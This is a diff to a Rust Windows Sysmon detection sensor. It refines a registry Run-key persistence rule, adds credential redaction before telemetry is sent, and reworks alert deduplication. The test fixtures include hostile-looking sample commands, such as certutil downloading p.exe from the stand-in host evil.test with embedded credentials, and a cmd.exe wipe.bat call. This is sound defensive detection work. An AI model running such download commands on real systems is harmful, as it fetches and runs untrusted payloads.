@@ -546,13 +546,7 @@ pub fn evaluate_process_event(ev: &ProcessCreateEvent) -> Option<RuleMatch> {
     }
 
     // 110003 (level 12): PowerShell -> python/python3 dari folder user/temp
-    // Kecualikan utilitas resmi Python per-user (`--version` / `-m ensurepip`) agar
-    // pemakaian developer di terminal PowerShell tidak memicu CRITICAL FP.
-    let benign_official_py = is_official_user_python_image(&img)
-        && (has_ws_prefixed_token(&cmd, "--version")
-            || contains_ws_pair(&pcmd, "-m", "ensurepip", true));
-    if !benign_official_py
-        && is_ps_binary(&pimg)
+    if is_ps_binary(&pimg)
         && contains_any(
             &img,
             &["\\temp\\", "\\appdata\\", "\\roaming\\", "\\users\\", "\\downloads\\", "\\desktop\\"],
@@ -842,13 +836,27 @@ pub fn evaluate_process_event(ev: &ProcessCreateEvent) -> Option<RuleMatch> {
     // 110041 (level 9): Persistence via Registry Run Keys pointing to user-writable path (T1547.001)
     if img.ends_with("\\reg.exe") {
         let matched = cmd.split(['\r', '\n']).any(|line| {
-            if let Some(after_add) = find_token_end(line, "add", true, true) {
-                let tail1 = &line[after_add..];
-                let after_run = find_token_end(tail1, "\\currentversion\\runonce", false, true)
-                    .or_else(|| find_token_end(tail1, "\\currentversion\\run", false, true));
-                if let Some(run_end) = after_run {
-                    return has_reg_or_schtask_writable_target(&tail1[run_end..]);
+            let Some(after_add) = find_token_end(line, "add", true, true) else {
+                return false;
+            };
+            let tail1 = &line[after_add..];
+            // Cek semua kandidat \currentversion\run(once) agar kemunculan RunOnce di belakang tidak menutupi Run di depan.
+            let mut scan_pos = 0;
+            while let Some(rel) = tail1[scan_pos..].find("\\currentversion\\run") {
+                let start = scan_pos + rel;
+                let base_end = start + "\\currentversion\\run".len();
+                let candidate_end = if tail1[base_end..].starts_with("once") {
+                    base_end + 4
+                } else {
+                    base_end
+                };
+                let bytes = tail1.as_bytes();
+                if candidate_end == bytes.len() || !is_word_byte(bytes[candidate_end]) {
+                    if has_reg_or_schtask_writable_target(&tail1[candidate_end..]) {
+                        return true;
+                    }
                 }
+                scan_pos = start + 1;
             }
             false
         });
@@ -904,6 +912,93 @@ pub fn evaluate_process_event(ev: &ProcessCreateEvent) -> Option<RuleMatch> {
         .map(|(_, _, m)| m)
 }
 
+/// Redaksi kredensial umum dari command line sebelum telemetri dikirim ke n8n / AI eksternal.
+pub fn redact_secrets(input: &str) -> String {
+    if input.is_empty() {
+        return String::new();
+    }
+    let mut out = String::with_capacity(input.len());
+    let mut rest = input;
+
+    // 1. Redaksi userinfo pada URL (scheme://user:pass@host)
+    while let Some(scheme_rel) = rest.find("://") {
+        let authority_start = scheme_rel + 3;
+        out.push_str(&rest[..authority_start]);
+        let after_scheme = &rest[authority_start..];
+        let auth_end = after_scheme
+            .find(|c: char| c.is_whitespace() || matches!(c, '/' | '?' | '#' | '"' | '\''))
+            .unwrap_or(after_scheme.len());
+        let authority = &after_scheme[..auth_end];
+        if let Some(at_pos) = authority.rfind('@') {
+            out.push_str("[REDACTED]@");
+            out.push_str(&authority[at_pos + 1..]);
+        } else {
+            out.push_str(authority);
+        }
+        rest = &after_scheme[auth_end..];
+    }
+    out.push_str(rest);
+
+    // 2. Redaksi pasangan header/flag sensitif (Bearer/Basic, --token/--password/-p, key=value)
+    let mut tokens: Vec<String> = out.split_whitespace().map(str::to_string).collect();
+    let sensitive_flags = [
+        "--password",
+        "-password",
+        "--passwd",
+        "--token",
+        "-token",
+        "--api-key",
+        "--apikey",
+        "--secret",
+        "-secret",
+        "--bearer",
+        "-p",
+    ];
+    let sensitive_prefixes = [
+        "--password=",
+        "-password=",
+        "--passwd=",
+        "--token=",
+        "-token=",
+        "--api-key=",
+        "--apikey=",
+        "--secret=",
+        "-secret=",
+        "password=",
+        "passwd=",
+        "token=",
+        "api_key=",
+        "apikey=",
+        "secret=",
+        "pwd=",
+        "pass=",
+    ];
+    let mut redact_next = false;
+    for tok in &mut tokens {
+        if redact_next {
+            *tok = "[REDACTED]".to_string();
+            redact_next = false;
+            continue;
+        }
+        let lower = tok.trim_matches(|c| matches!(c, '"' | '\'')).to_ascii_lowercase();
+        if lower == "bearer" || lower == "basic" || sensitive_flags.contains(&lower.as_str()) {
+            redact_next = true;
+            continue;
+        }
+        if let Some(eq_idx) = tok.find('=') {
+            let prefix_lower = tok[..=eq_idx]
+                .trim_start_matches(|c| matches!(c, '"' | '\''))
+                .to_ascii_lowercase();
+            if sensitive_prefixes.iter().any(|p| prefix_lower.ends_with(p)) {
+                let mut kept = tok[..=eq_idx].to_string();
+                kept.push_str("[REDACTED]");
+                *tok = kept;
+            }
+        }
+    }
+    tokens.join(" ")
+}
+
 /// Bangun payload JSON yang kompatibel dengan `/api/agent/webhook/alert` dan node n8n `Ekstrak Chain`.
 pub fn build_process_chain_payload(
     agent_id: &str,
@@ -918,6 +1013,9 @@ pub fn build_process_chain_payload(
     } else {
         chrono::Utc::now().to_rfc3339()
     };
+
+    let safe_cmd = redact_secrets(&ev.command_line);
+    let safe_parent_cmd = redact_secrets(&ev.parent_command_line);
 
     json!({
         "rule": {
@@ -939,9 +1037,9 @@ pub fn build_process_chain_payload(
             "win": {
                 "eventdata": {
                     "image": ev.image,
-                    "commandLine": ev.command_line,
+                    "commandLine": safe_cmd,
                     "parentImage": ev.parent_image,
-                    "parentCommandLine": ev.parent_command_line,
+                    "parentCommandLine": safe_parent_cmd,
                     "user": ev.user,
                     "processId": ev.process_id,
                     "parentProcessId": ev.parent_process_id,
@@ -954,7 +1052,7 @@ pub fn build_process_chain_payload(
     })
 }
 
-/// Dedup sederhana lokal untuk mencegah alert burst jika proses identik berulang dalam 60 detik.
+/// Dedup sederhana lokal berbasis pengiriman berhasil untuk mencegah alert burst dalam 60 detik.
 pub struct ChainDedupCache {
     seen: HashMap<String, Instant>,
     ttl: Duration,
@@ -970,26 +1068,51 @@ impl ChainDedupCache {
         }
     }
 
-    pub fn should_emit(&mut self, rule_id: &str, ev: &ProcessCreateEvent, now: Instant) -> bool {
-        let key = format!(
+    fn key_for(rule_id: &str, ev: &ProcessCreateEvent) -> String {
+        format!(
             "{}|{}|{}",
             rule_id,
             ev.image.to_ascii_lowercase(),
             ev.command_line
-        );
+        )
+    }
+
+    pub fn is_duplicate(&mut self, rule_id: &str, ev: &ProcessCreateEvent, now: Instant) -> bool {
+        let key = Self::key_for(rule_id, ev);
         if let Some(prev) = self.seen.get(&key) {
             if now.duration_since(*prev) < self.ttl {
-                return false;
+                return true;
             }
+            self.seen.remove(&key);
         }
-        if self.seen.len() >= self.max_entries {
+        false
+    }
+
+    pub fn record_sent(&mut self, rule_id: &str, ev: &ProcessCreateEvent, now: Instant) {
+        let key = Self::key_for(rule_id, ev);
+        if !self.seen.contains_key(&key) && self.seen.len() >= self.max_entries {
             let ttl = self.ttl;
             self.seen.retain(|_, t| now.duration_since(*t) < ttl);
             if self.seen.len() >= self.max_entries {
-                self.seen.clear();
+                if let Some(oldest_key) = self
+                    .seen
+                    .iter()
+                    .min_by_key(|(_, t)| *t)
+                    .map(|(k, _)| k.clone())
+                {
+                    self.seen.remove(&oldest_key);
+                }
             }
         }
         self.seen.insert(key, now);
+    }
+
+    #[cfg(test)]
+    pub fn should_emit(&mut self, rule_id: &str, ev: &ProcessCreateEvent, now: Instant) -> bool {
+        if self.is_duplicate(rule_id, ev, now) {
+            return false;
+        }
+        self.record_sent(rule_id, ev, now);
         true
     }
 }
@@ -1012,9 +1135,8 @@ pub fn spawn_sysmon_monitor(
 
     tokio::spawn(async move {
         let interval = Duration::from_secs(poll_secs.max(1));
-        let mut dedup = ChainDedupCache::new(Duration::from_secs(60));
+        let dedup = Arc::new(std::sync::Mutex::new(ChainDedupCache::new(Duration::from_secs(60))));
         let mut last_record_id: Option<u64> = None;
-
         let post_sem = Arc::new(tokio::sync::Semaphore::new(8));
         info!(poll_secs, "sensor process-chain Sysmon ID 1 aktif");
 
@@ -1044,8 +1166,8 @@ pub fn spawn_sysmon_monitor(
                 let events = match tokio::task::spawn_blocking(move || query_sysmon_after(query_after)).await {
                     Ok(Ok(evs)) => evs,
                     Ok(Err(e)) => {
-                        warn!(error = %e, "gagal query wevtutil Sysmon, reset watermark");
-                        last_record_id = None;
+                        // Pertahankan watermark lama saat query gagal sementara agar event baru tidak terlewat.
+                        warn!(error = %e, last_record_id = cur_after, "gagal query wevtutil Sysmon, pertahankan watermark");
                         break;
                     }
                     Err(e) => {
@@ -1065,9 +1187,13 @@ pub fn spawn_sysmon_monitor(
                         max_id = ev.record_id;
                     }
                     if let Some(m) = evaluate_process_event(&ev) {
-                        if !dedup.should_emit(m.rule_id, &ev, Instant::now()) {
+                        if dedup.lock().unwrap().is_duplicate(m.rule_id, &ev, Instant::now()) {
                             continue;
                         }
+                        let Ok(permit) = post_sem.clone().try_acquire_owned() else {
+                            warn!(rule_id = m.rule_id, image = %ev.image, "antrean pengiriman process-chain penuh (maks 8), drop sementara");
+                            continue;
+                        };
                         warn!(
                             rule_id = m.rule_id,
                             level = m.level,
@@ -1081,12 +1207,14 @@ pub fn spawn_sysmon_monitor(
                         let sec = webhook_secret.clone();
                         let tok = poll_token.clone();
                         let label = format!("process-chain:{}:{}", m.rule_id, ev.image);
-                        let sem = post_sem.clone();
+                        let dedup_c = dedup.clone();
+                        let ev_c = ev.clone();
+                        let rid = m.rule_id;
                         tokio::spawn(async move {
-                            let Ok(_permit) = sem.acquire_owned().await else {
-                                return;
-                            };
-                            crate::post_payload_with_retry(&c, &wh, &sec, &tok, &payload, &label).await;
+                            let _permit = permit;
+                            if crate::post_payload_with_retry(&c, &wh, &sec, &tok, &payload, &label).await {
+                                dedup_c.lock().unwrap().record_sent(rid, &ev_c, Instant::now());
+                            }
                         });
                     }
                 }
@@ -1311,11 +1439,11 @@ mod tests {
         );
         assert_eq!(evaluate_process_event(&allow_agy), None);
 
-        // Allowlist 110031 (--version on official Python, bahkan bila dijalankan dari PowerShell)
+        // Allowlist 110031 (--version on official Python via explorer/cmd)
         let allow_ver = mk_event(
             r"C:\Users\Ravi\AppData\Local\Programs\Python\Python312\python.exe",
             r"C:\Users\Ravi\AppData\Local\Programs\Python\Python312\python.exe --version",
-            r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            r"C:\Windows\explorer.exe",
             "",
         );
         assert_eq!(evaluate_process_event(&allow_ver), None);
@@ -1542,6 +1670,23 @@ mod tests {
             payload["data"]["win"]["eventdata"]["parentCommandLine"],
             "cmd.exe /c wipe.bat"
         );
+
+        // Redaksi kredensial pada commandLine dan parentCommandLine
+        let secret_ev = mk_event(
+            r"C:\Windows\System32\certutil.exe",
+            "certutil.exe -urlcache -f https://alice:SuperSecret@evil.test/p.exe --token my-secret-tok -p p@ssw0rd",
+            r"C:\Windows\System32\cmd.exe",
+            "cmd.exe /c curl -H \"Authorization: Bearer tok-abc\" --api-key=key123",
+        );
+        let secret_m = evaluate_process_event(&secret_ev).unwrap();
+        let red_payload = build_process_chain_payload("004", "pc-kasir", &secret_ev, &secret_m);
+        let red_cmd = red_payload["data"]["win"]["eventdata"]["commandLine"].as_str().unwrap();
+        let red_pcmd = red_payload["data"]["win"]["eventdata"]["parentCommandLine"].as_str().unwrap();
+        assert!(!red_cmd.contains("SuperSecret"));
+        assert!(!red_cmd.contains("my-secret-tok"));
+        assert!(!red_cmd.contains("p@ssw0rd"));
+        assert!(!red_pcmd.contains("tok-abc"));
+        assert!(!red_pcmd.contains("key123"));
 
         let mut dedup = ChainDedupCache::new(Duration::from_secs(60));
         let t0 = Instant::now();
